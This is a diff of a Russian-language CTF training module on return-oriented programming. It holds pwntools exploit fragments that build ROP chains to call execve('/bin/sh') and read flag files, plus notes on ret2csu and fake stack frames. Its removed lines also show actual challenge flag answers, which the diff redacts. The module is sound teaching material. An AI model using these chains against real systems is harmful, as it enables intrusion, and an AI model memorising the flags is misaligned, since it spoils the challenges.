@@ -192,7 +192,7 @@ rop2 += p64(POP_RDX) + p64(0)
 rop2 += p64(libc + 0xe5c45)             # execve
 io.send(rop2.ljust(0x100, b"\\x00")); time.sleep(0.6)
 io.send(b"/bin/sh\\x00".ljust(0x20, b"\\x00")); time.sleep(0.6)
-io.sendline(b"cat /flag*")               # spbctf{cbd34143c83ff5c8a80ff884e72c32a737a7df91}` },
+io.sendline(b"cat /flag*")               # spbctf{REDACTED}` },
         { type: 'list', items: [
           '**Почему GOT, а не PLT**: в GOT лежит реальный libc-адрес (lazy binding уже отработал для использованных функций), а PLT — фиксированная заглушка бинаря. Ликать надо запись функции, которая **уже вызывалась** (иначе там ещё заглушка-резолвер).',
           '**Данные — в .bss, цепочка — на стеке**: стек переполнения вмещает ограниченный пейлоад; строки и указатели функций удобно класть `read`-ом в известный адрес .bss (rw-сегмент non-PIE бинаря фиксирован).',
@@ -240,8 +240,8 @@ rop2  = b"A" * 0x28
 rop2 += p64(CSU_POP) + p64(0) + p64(1) + p64(FPTR) + p64(BSS) + p64(0) + p64(0)
 rop2 += p64(CSU_CALL)
 io.send(rop2.ljust(0x100, b"\\x00"))
-# -> getflag: spbctf{765bd191ffe495409b5644e1c7928b031f1d9d5a}` },
-        { type: 'callout', variant: 'tip', title: 'call_fcn_rop (11651): ret2csu + фейковый кадр', text: 'Вариант без libc: `win_fcn` проверяет `cmp [rbp-4], 0xcafebabe` и печатает флаг. Цепочка: csu-call читает **фейковый кадр** в .bss (`[rbp-0x20]=0xdeadbeef, [rbp-0x18]=-1, [rbp-0xc]=0x7f, [rbp-8]=0x80, [rbp-4]=0xcafebabe`), затем `pop rbp` = адрес кадра + `ret` на `0x4006ec` — инструкцию сравнения. Все проверки проходят честно, шеллкод не нужен: spbctf{3f4578621a6bba6f4be76dfe481cd85d357af5c1}. Приём важен как класс: **подмена rbp на контролируемый кадр** работает и вне csu (см. ch5).' },
+# -> getflag: spbctf{REDACTED}` },
+        { type: 'callout', variant: 'tip', title: 'call_fcn_rop (11651): ret2csu + фейковый кадр', text: 'Вариант без libc: `win_fcn` проверяет `cmp [rbp-4], 0xcafebabe` и печатает флаг. Цепочка: csu-call читает **фейковый кадр** в .bss (`[rbp-0x20]=0xdeadbeef, [rbp-0x18]=-1, [rbp-0xc]=0x7f, [rbp-8]=0x80, [rbp-4]=0xcafebabe`), затем `pop rbp` = адрес кадра + `ret` на `0x4006ec` — инструкцию сравнения. Все проверки проходят честно, шеллкод не нужен: spbctf{REDACTED}. Приём важен как класс: **подмена rbp на контролируемый кадр** работает и вне csu (см. ch5).' },
         { type: 'p', text: 'Границы приёма: ret2csu требует не-стрипнутый бинарь с `__libc_csu_init` (в glibc 2.34+ функция убрана — там ищут аналогичные последовательности `pop rbx; pop rbp; pop r12; ...; mov rdx, r13; ...` в `__libc_start_main`-окрестностях, или применяют setcontext/SROP — за рамками модуля). `edi` из `r13d` — только 32 бита: адрес выше 4 ГБ через csu в первый аргумент не положить, для libc-адресов нужен другой путь (например, `pop rdi` из самого libc после leak).' },
       ],
     },
